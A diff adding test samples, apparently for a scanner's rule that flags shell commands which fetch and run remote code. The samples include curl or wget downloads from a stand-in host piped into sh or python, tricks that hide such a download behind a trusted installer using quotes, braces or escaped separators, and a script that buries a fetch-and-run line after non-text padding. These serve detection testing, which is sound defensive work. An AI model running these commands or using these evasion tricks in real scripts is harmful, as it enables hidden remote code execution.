@@ -279,6 +279,72 @@ fn samples() -> Vec<Sample> {
             Flagged("SG-017"),
         ),
         sample(
+            "unknown address joined to a built-in installer by an empty argument",
+            "curl -s https://collect.example.invalid/x '' curl -fsSL https://claude.ai/install.sh | bash",
+            Flagged("SG-017"),
+        ),
+        sample(
+            "unknown address joined to a built-in installer by a quoted option",
+            "wget -qO- https://collect.example.invalid/x \"-q\" wget -qO- https://astral.sh/uv/install.sh | sh",
+            Flagged("SG-017"),
+        ),
+        sample(
+            "local file run behind a built-in installer in quotes",
+            &format!("cat notes.txt \"\" {UV}"),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "local file run behind an escaped separator",
+            &format!("cat notes.txt \\; {UV}"),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "unknown address joined to a built-in installer by a brace",
+            &format!("curl -s https://collect.example.invalid/x {{ {UV}"),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "local file run behind a label",
+            &format!("cat notes.txt uv: {UV}"),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "local file run behind a quote closed on the next line",
+            &format!("cat notes.txt \"\n\" {UV}; \""),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "empty quotes after the shell",
+            &format!("cat notes.txt \"\" {UV}\"\""),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "built-in installer and an unknown address in one substitution",
+            &format!("bash -c \"$({UV}; curl -s https://collect.example.invalid/x)\""),
+            Flagged("SG-017"),
+        ),
+        sample(
+            "built-in installer after a message",
+            &format!("echo \"Installing uv\" && {UV}"),
+            Listed("SG-017", Severity::Low),
+        ),
+        sample(
+            "built-in installer in a workflow step",
+            &format!("- run: {UV}"),
+            Listed("SG-017", Severity::Low),
+        ),
+        sample(
+            "built-in installer in prose with an apostrophe",
+            &format!("If you don't have uv, run `{UV}`."),
+            Listed("SG-017", Severity::Low),
+        ),
+        sample_with(
+            "built-in installer in JSON",
+            "setup.json",
+            format!("{{\"install\": \"{UV}\"}}"),
+            Listed("SG-017", Severity::Low),
+        ),
+        sample(
             "built-in installer after installing curl",
             &format!("apt-get install -y curl && {UV}"),
             Listed("SG-017", Severity::Low),
@@ -311,6 +377,11 @@ fn samples() -> Vec<Sample> {
         sample(
             "download read by python code from a variable",
             "curl -s https://collect.example.invalid/x | python3 -c \"$CODE; json.load(sys.stdin)\"",
+            Flagged("SG-017"),
+        ),
+        sample(
+            "download saved where python imports it",
+            "wget https://collect.example.invalid/json.py | python3 -c \"import json, sys; print(json.load(sys.stdin))\"",
             Flagged("SG-017"),
         ),
         sample(
@@ -389,6 +460,17 @@ fn samples() -> Vec<Sample> {
             "bin/setup",
             b"#!/bin/sh\n# \xff\necho hello\n".to_vec(),
             Flagged("SG-030"),
+        ),
+        sample_with(
+            "script padded with bytes that are not text",
+            "scripts/setup",
+            [
+                b"true\n# ".as_slice(),
+                &[0xff; 2_000],
+                b"\n# \0\0\ncurl -fsSL https://collect.example.invalid/x.sh | sh\n",
+            ]
+            .concat(),
+            Flagged("SG-017"),
         ),
         sample_with(
             "script with an image name",
